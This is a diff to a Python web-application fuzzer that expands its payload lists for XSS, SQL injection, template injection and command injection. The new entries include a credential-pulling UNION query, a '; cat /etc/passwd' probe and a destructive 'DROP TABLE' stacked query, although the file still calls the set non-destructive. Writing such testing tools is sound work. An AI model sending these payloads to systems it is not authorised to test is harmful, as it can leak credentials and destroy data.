@@ -1,9 +1,9 @@
 """
-TOOL 5 — Input Fuzzer (Web Applications)
+TOOL 5  -- Input Fuzzer (Web Applications)
 ========================================
 A production-quality CLI tool for safe, low-noise input fuzzing of web
 applications. Sends curated payload sets for XSS, SQL Injection, SSTI,
-path traversal, and command injection — then analyzes responses for
+path traversal, and command injection  -- then analyzes responses for
 reflection, error signatures, status anomalies, and timing differences.
 
 What fuzzing is (interview-ready):
@@ -11,7 +11,7 @@ What fuzzing is (interview-ready):
   behavior. For web apps it helps identify unsanitized input handling,
   error leakage, or reflection of user-controlled data in responses.
 
-Why reflection ≠ vulnerability:
+Why reflection != vulnerability:
   Reflection is a signal, not proof. If output is contextually encoded
   (e.g., HTML-entity-encoded inside an attribute), XSS may not be
   exploitable. Similarly, a SQL error string may come from a sanitized
@@ -38,11 +38,11 @@ Sample output:
   Category: xss
   Baseline: 200 (1523 bytes, 45ms)
 
-[HIGH] XSS reflection in HTML attribute: "'><img src=x onerror=alert(1)>  →  param "q" (200, 1580 bytes)
-[MED]  XSS reflection in body: <script>alert(1)</script>  →  param "q" (200, 1567 bytes)
-[LOW]  WAF / blocking detected: <svg/onload=alert(1)>  →  param "q" (403, 0 bytes)
-[MED]  SQL error signature: ' OR '1'='1  →  param "q" (500, "You have an error in your SQL syntax")
-[LOW]  Response time anomaly: ' OR SLEEP(2)--  →  param "q" (200, 2340ms vs baseline 45ms)
+[HIGH] XSS reflection in HTML attribute: "'><img src=x onerror=alert(1)>  ->  param "q" (200, 1580 bytes)
+[MED]  XSS reflection in body: <script>alert(1)</script>  ->  param "q" (200, 1567 bytes)
+[LOW]  WAF / blocking detected: <svg/onload=alert(1)>  ->  param "q" (403, 0 bytes)
+[MED]  SQL error signature: ' OR '1'='1  ->  param "q" (500, "You have an error in your SQL syntax")
+[LOW]  Response time anomaly: ' OR SLEEP(2)--  ->  param "q" (200, 2340ms vs baseline 45ms)
 
 Summary: 3 potential issues, 1 WAF block, 1 timing anomaly
 
@@ -83,7 +83,7 @@ class Finding:
 
 
 # ---------------------------------------------------------------------------
-# Payload sets — curated, non-destructive, interview-explainable
+# Payload sets  -- curated, non-destructive, interview-explainable
 # ---------------------------------------------------------------------------
 # Why these specific payloads:
 # - XSS: cover script tags, event handlers, SVG, and polyglot patterns.
@@ -101,21 +101,52 @@ XSS_PAYLOADS = [
     "'-alert(1)-'",
     '<img src=x onerror=prompt(1)>',
     '<body onload=alert(1)>',
+    # Advanced XSS payloads
+    '<details/open/ontoggle=alert(1)>',
+    '<marquee onstart=alert(1)>',
+    '<math><mtext><table><mglyph><style><!--</style><img src=x onerror=alert(1)>',
+    '" autofocus onfocus=alert(1) x="',
+    '\'">' + '<iframe src=javascript:alert(1)>',
+    # DOM XSS probes
+    '#<script>alert(1)</script>',
+    'javascript:/*--></title></style></textarea></script><svg/onload=alert(1)//>',
 ]
 
 SQLI_PAYLOADS = [
+    # Error-based
     "' OR '1'='1",
     '" OR "1"="1',
-    "' UNION SELECT NULL--",
+    "' AND EXTRACTVALUE(1,CONCAT(0x7e,VERSION()))--",
+    "' AND UPDATEXML(1,CONCAT(0x7e,VERSION()),1)--",
+    "' AND (SELECT 1 FROM (SELECT COUNT(*),CONCAT(VERSION(),FLOOR(RAND(0)*2))x FROM information_schema.tables GROUP BY x)a)--",
+    # Boolean-based blind
     "1' AND 1=1--",
     "1' AND 1=2--",
-    "' OR SLEEP(2)--",            # time-based blind hint
-    "1; WAITFOR DELAY '0:0:2'--", # MSSQL time-based
-    "' AND EXTRACTVALUE(1,CONCAT(0x7e,VERSION()))--",
+    "1' AND SUBSTRING(@@version,1,1)='5'--",
+    "1 AND 1=1",
+    "1 AND 1=2",
+    # Union-based
+    "' UNION SELECT NULL--",
+    "' UNION SELECT NULL,NULL--",
+    "' UNION SELECT NULL,NULL,NULL--",
+    "' UNION ALL SELECT 1,2,3--",
+    "1' UNION SELECT username,password FROM users--",
+    # Time-based blind
+    "' OR SLEEP(2)--",
+    "1; WAITFOR DELAY '0:0:2'--",
+    "' OR BENCHMARK(5000000,SHA1('test'))--",
+    "1' AND (SELECT * FROM (SELECT SLEEP(2))a)--",
+    # Stacked queries
+    "'; DROP TABLE test--",
+    "1; SELECT pg_sleep(2)--",
+    # Database fingerprinting
+    "' AND @@version--",
+    "' AND version()--",
+    "' AND sqlite_version()--",
 ]
 
 SSTI_PAYLOADS = [
-    "{{7*7}}",           # Jinja2 / Twig → should render "49"
+    "{{7*7}}",           # Jinja2 / Twig -> should render "49"
     "${7*7}",            # Freemarker
     "#{7*7}",            # Ruby ERB / Java EL
     "<%= 7*7 %>",        # ERB
@@ -134,6 +165,19 @@ CMDI_PAYLOADS = [
     "| echo vulnerable",
     "`echo vulnerable`",
     "$(echo vulnerable)",
+    # Advanced command injection
+    "; id",
+    "| id",
+    "; whoami",
+    "| whoami",
+    "& echo vulnerable &",        # Windows cmd chaining
+    "; cat /etc/passwd",
+    "| type C:\\windows\\win.ini",  # Windows
+    "$(sleep 2)",                  # Time-based detection
+    "`sleep 2`",                   # Backtick time-based
+    "; ping -c 2 127.0.0.1",      # Network-based detection
+    "\n echo vulnerable",          # Newline injection
+    "a]| echo vulnerable",         # Array parameter injection
 ]
 
 PAYLOAD_MAP: Dict[str, List[str]] = {
@@ -146,7 +190,7 @@ PAYLOAD_MAP: Dict[str, List[str]] = {
 
 
 # ---------------------------------------------------------------------------
-# SQL error signatures — database-specific strings that indicate unhandled
+# SQL error signatures  -- database-specific strings that indicate unhandled
 # SQL errors. These are strong signals (not proof) of injection points.
 # ---------------------------------------------------------------------------
 _SQL_ERROR_PATTERNS = [
@@ -256,11 +300,11 @@ def fuzz_param(
     """Fuzz a single parameter and analyze responses.
 
     Detection signals:
-    1. Reflection — payload appears in response body (XSS, SSTI).
-    2. Error signature — database error strings (SQLi).
-    3. Content match — known file contents (path traversal) or eval result (SSTI).
-    4. Status anomaly — 500 where baseline was 200, or 403 (WAF block).
-    5. Timing anomaly — response significantly slower than baseline (blind SQLi).
+    1. Reflection  -- payload appears in response body (XSS, SSTI).
+    2. Error signature  -- database error strings (SQLi).
+    3. Content match  -- known file contents (path traversal) or eval result (SSTI).
+    4. Status anomaly  -- 500 where baseline was 200, or 403 (WAF block).
+    5. Timing anomaly  -- response significantly slower than baseline (blind SQLi).
     """
     findings: List[Finding] = []
 
@@ -309,7 +353,7 @@ def fuzz_param(
                 if m:
                     findings.append(Finding(
                         "MED", "sqli",
-                        f'SQL error signature: {payload} → "{m.group()}"',
+                        f'SQL error signature: {payload} -> "{m.group()}"',
                         param, payload, status, elapsed,
                     ))
                     break
@@ -318,7 +362,7 @@ def fuzz_param(
             if status >= 500 and baseline_status < 500:
                 findings.append(Finding(
                     "MED", "sqli",
-                    f"Server error on SQLi payload: {payload} → {status}",
+                    f"Server error on SQLi payload: {payload} -> {status}",
                     param, payload, status, elapsed,
                 ))
 
@@ -327,7 +371,7 @@ def fuzz_param(
             # 49 in body but not in payload means expression was evaluated
             findings.append(Finding(
                 "HIGH", "ssti",
-                f"SSTI expression evaluated: {payload} → response contains '{_SSTI_MARKER}'",
+                f"SSTI expression evaluated: {payload} -> response contains '{_SSTI_MARKER}'",
                 param, payload, status, elapsed,
             ))
 
@@ -356,7 +400,7 @@ def fuzz_param(
         if elapsed > baseline_ms + 1500:
             findings.append(Finding(
                 "LOW", "timing",
-                f"Response time anomaly: {payload} → {elapsed}ms (baseline {baseline_ms}ms)",
+                f"Response time anomaly: {payload} -> {elapsed}ms (baseline {baseline_ms}ms)",
                 param, payload, status, elapsed,
             ))
 
@@ -371,7 +415,7 @@ def _print_findings(findings: List[Finding]) -> None:
     findings.sort(key=lambda f: severity_order.get(f.level, 9))
 
     for f in findings:
-        print(f"  [{f.level:4s}] {f.message}  →  param \"{f.param}\" ({f.status_code}, {f.response_ms}ms)")
+        print(f"  [{f.level:4s}] {f.message}  ->  param \"{f.param}\" ({f.status_code}, {f.response_ms}ms)")
 
 
 def _findings_to_json(findings: List[Finding]) -> List[dict]:
@@ -383,7 +427,7 @@ def _findings_to_json(findings: List[Finding]) -> List[dict]:
 # ---------------------------------------------------------------------------
 def main() -> None:
     parser = argparse.ArgumentParser(
-        description="Safe input fuzzer — reflection, error, and timing analysis (no exploitation)",
+        description="Safe input fuzzer  -- reflection, error, and timing analysis (no exploitation)",
     )
     parser.add_argument("--url", required=True, help="Target URL")
     parser.add_argument("--method", choices=["GET", "POST"], default="GET", help="HTTP method")
